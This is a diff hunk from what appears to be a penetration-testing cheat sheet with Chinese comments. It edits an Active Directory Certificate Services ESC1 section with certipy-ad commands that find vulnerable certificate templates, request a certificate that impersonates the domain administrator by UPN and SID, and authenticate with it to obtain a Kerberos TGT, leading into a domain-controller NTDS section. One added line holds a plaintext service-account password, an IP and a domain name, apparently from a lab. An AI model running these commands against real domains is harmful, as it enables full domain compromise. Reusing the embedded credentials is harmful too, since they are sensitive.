@@ -2135,9 +2135,12 @@ certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable
 certipy-ad find -u "$USER@$DOMAIN" -p "$PASS" -dc-ip $IP -vulnerable -stdout
 
 # 请求证书 
-certipy-ad req -u "$USER" -p "$PASS" -ca DOM-CA -template VulnESC1  -upn administrator@$DOMAIN -dc-ip "$IP" 
+certipy-ad req -u 'svc_ca@WELCOME.local' -p 'newP@ssword2022' -dc-ip '10.0.30.53' -target 'DC01.WELCOME.LOCAL' -ca 'WELCOME-CA' -template 'Welcome-Template' -upn 'administrator@WELCOME.local' -sid 'S-1-5-21-141921413-1529318470-1830575104-500'
+
+certipy-ad req -u "$ENROLL_USER" -p "$ENROLL_PASS" -dc-ip "$DC_IP" -target "$TARGET_HOST" -ca "$CA_NAME" -template "$TEMPLATE_NAME" -upn "$TARGET_UPN" -sid "$TARGET_SID"
+
 # 证书认证拿 TGT 
-certipy auth -pfx admin.pfx -dc-ip "$DC_IP"
+certipy-ad auth -pfx administrator.pfx -dc-ip "$IP"
 
 
 ### 27. DOMAIN CONTROLLER / NTDS!
